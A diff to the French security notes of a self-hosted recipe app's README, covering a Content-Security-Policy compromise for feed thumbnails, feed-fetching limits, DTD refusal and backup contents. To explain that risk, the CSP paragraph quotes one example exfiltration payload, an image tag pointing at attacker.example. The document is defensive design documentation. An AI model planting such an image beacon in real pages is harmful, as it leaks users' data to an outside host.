@@ -63,7 +63,27 @@ Son fonctionnement :
   - Les pages ne peuvent pas être affichées dans un autre site.
   - Une Content-Security-Policy ne permet que les scripts et connexions de
     l'application. HSTS n'est pas envoyé, parce qu'il briserait les ports
-    en `http://`.
+    en `http://`. `Referrer-Policy: no-referrer` accompagne chaque réponse.
+  - **Des images de n'importe quel hôte `https://` (un compromis).** La page
+    Fils affiche la vignette de chaque article directement depuis le
+    blogue : la politique de la page principale permet donc les images de
+    n'importe quel hôte `https://`. Elle ne peut pas se limiter à la page
+    Fils, qui fait partie de la même page (`#feeds`), et vaut donc pour
+    toute l'application : un futur bogue qui laisserait entrer du balisage
+    dans une page pourrait charger une image de n'importe où, par exemple
+    `<img src="https://attacker.example/?d=…">`, une façon de faire sortir
+    des données que les règles de connexion ferment autrement. Les scripts
+    et les connexions restent limités à l'application, et aucun référent
+    n'accompagne une telle image non plus. Le port d'On mange quoi? garde la
+    règle stricte. L'hôte du blogue voit l'adresse de votre appareil quand
+    la liste est affichée, sauf si la liste des recettes est en titres
+    (aucune vignette n'est alors chargée). Les vignettes ne sont gardées que
+    d'adresses `https://` au nom d'allure publique : pas d'adresse IP, de
+    nom d'utilisateur, d'autre port, de `localhost`, de nom sans point ni de
+    nom local (`.local`, `.lan`, `.home`, `.internal`, `.localhost`). Le nom
+    n'est pas résolu : un nom dont le DNS pointe vers une adresse du réseau
+    local n'est donc pas détecté; le navigateur y enverrait une requête GET
+    à l'aveugle, dont une page ne peut pas lire la réponse.
 - **Tout ce qui entre est traité comme hostile.**
   - **Téléversements** : au plus 20 Mo, vérifiés par leur contenu plutôt
     que leur extension. Une requête est coupée dès qu'elle dépasse sa
@@ -114,6 +134,14 @@ Son fonctionnement :
   - **Pages téléchargées** : au plus 10 Mo et 30 secondes en tout, quelle
     que soit la lenteur du serveur, depuis des adresses publiques seulement; chaque redirection est vérifiée
     de nouveau.
+  - **Fils** : ils passent par le même client et les mêmes limites, de la
+    page du site au fil qu'elle nomme et à chaque article prévisualisé ou
+    ajouté; une actualisation prend au plus 2 minutes, 4 fils à la fois, et
+    au plus 50 fils peuvent être ajoutés. L'analyseur de fils ne va jamais
+    rien chercher lui-même. Un fil avec une déclaration de type de document
+    ou d'entité (DTD) est refusé, comme les anciens fils RSS 0.91 de
+    Netscape, qui en ont une. Le texte des fils n'est affiché que comme
+    texte.
   - **Connexions sortantes** (courriel, liens, cPanel, Let's Encrypt) : le
     certificat est vérifié d'après les racines à jour de l'image, et les
     chaînes passant par une clé d'autorité compromise connue sont refusées
@@ -138,7 +166,10 @@ Son fonctionnement :
   notification et les destinataires récents, le nom et les adresses HTTPS,
   ainsi que `encryption.key`, `admin-password.json` et `data/https/` (le
   certificat et l'identifiant cPanel). Une sauvegarde contient quand même
-  chaque recette, note et photo, sans chiffrement.
+  chaque recette, note et photo, sans chiffrement. Les éléments des fils
+  autres que les écartés sont aussi laissés de côté (ils reviennent à la
+  prochaine actualisation), et les validateurs de cache des fils sont
+  effacés.
 - **Le jeton cPanel** ne peut gérer que le nom enregistré par
   l'application, mais du code qui tournerait dans le conteneur aurait le
   jeton lui-même : donnez-lui une date d'expiration et, là où cPanel le
